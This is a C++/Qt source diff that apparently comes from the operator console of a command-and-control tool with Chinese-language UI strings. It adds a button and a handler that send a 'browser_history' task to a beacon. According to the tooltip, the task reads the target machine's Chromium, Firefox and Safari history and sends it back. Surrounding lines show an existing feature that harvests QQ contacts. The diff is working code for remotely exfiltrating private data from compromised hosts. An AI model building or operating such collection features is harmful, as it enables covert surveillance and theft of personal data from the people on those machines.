@@ -185,6 +185,15 @@ void TerminalWorkspace::setupUi() {
     m_beaconBadge->setProperty("role", QStringLiteral("workspaceBadge"));
     tbLayout->addWidget(m_beaconBadge);
 
+    m_browserHistoryBtn = new QPushButton(tr("获取浏览器历史"), toolbar);
+    m_browserHistoryBtn->setObjectName(QStringLiteral("terminalBrowserHistoryBtn"));
+    m_browserHistoryBtn->setIcon(theme::svgIcon(QStringLiteral("events"), theme::Tokens::textSecondary, 14));
+    m_browserHistoryBtn->setIconSize(QSize(14, 14));
+    m_browserHistoryBtn->setFixedHeight(30);
+    m_browserHistoryBtn->setToolTip(tr("下发 browser_history 任务（browser=all），读取目标本机 Chromium/Firefox/Safari 浏览历史"));
+    connect(m_browserHistoryBtn, &QPushButton::clicked, this, &TerminalWorkspace::collectBrowserHistory);
+    tbLayout->addWidget(m_browserHistoryBtn);
+
     m_qqContactsBtn = new QPushButton(tr("获取 QQ 联系人"), toolbar);
     m_qqContactsBtn->setObjectName(QStringLiteral("terminalQQContactsBtn"));
     m_qqContactsBtn->setIcon(theme::svgIcon(QStringLiteral("profile"), theme::Tokens::textSecondary, 14));
@@ -682,6 +691,41 @@ void TerminalWorkspace::clearOutput() {
         renderInputLine();
         syncConsoleCursor();
     }
+}
+
+void TerminalWorkspace::collectBrowserHistory() {
+    if (!m_api || m_beacon.id.isEmpty()) {
+        return;
+    }
+    const QString encodedId = QString::fromLatin1(QUrl::toPercentEncoding(m_beacon.id));
+    QPointer<TerminalWorkspace> guard(this);
+    m_api->postJson(
+        QStringLiteral("/agents/%1/browser_history").arg(encodedId),
+        QJsonObject{{QStringLiteral("browser"), QStringLiteral("all")}},
+        [guard](const QByteArray& body, int status, const QString& err) {
+            if (!guard) {
+                return;
+            }
+            if (!err.isEmpty() || status < 200 || status >= 300) {
+                const QString reason = err.isEmpty() ? tr("HTTP %1").arg(status) : err;
+                guard->appendOutput(tr("[浏览器历史] 下发失败: %1").arg(reason), QStringLiteral("error"));
+                return;
+            }
+            QJsonObject root = QJsonDocument::fromJson(body).object();
+            QJsonObject data = root.value(QStringLiteral("data")).toObject();
+            if (data.isEmpty()) {
+                data = root;
+            }
+            const QString taskId = data.value(QStringLiteral("task_id")).toVariant().toString();
+            const QString taskStatus = data.value(QStringLiteral("status")).toString();
+            if (taskStatus == QLatin1String("pending_approval")) {
+                guard->appendOutput(tr("[浏览器历史] 已提交审批（任务 #%1）").arg(taskId),
+                                    QStringLiteral("success"));
+            } else {
+                guard->appendOutput(tr("[浏览器历史] 已下发采集任务 #%1，等待目标回传...").arg(taskId),
+                                    QStringLiteral("success"));
+            }
+        });
 }
 
 void TerminalWorkspace::collectQQContacts() {
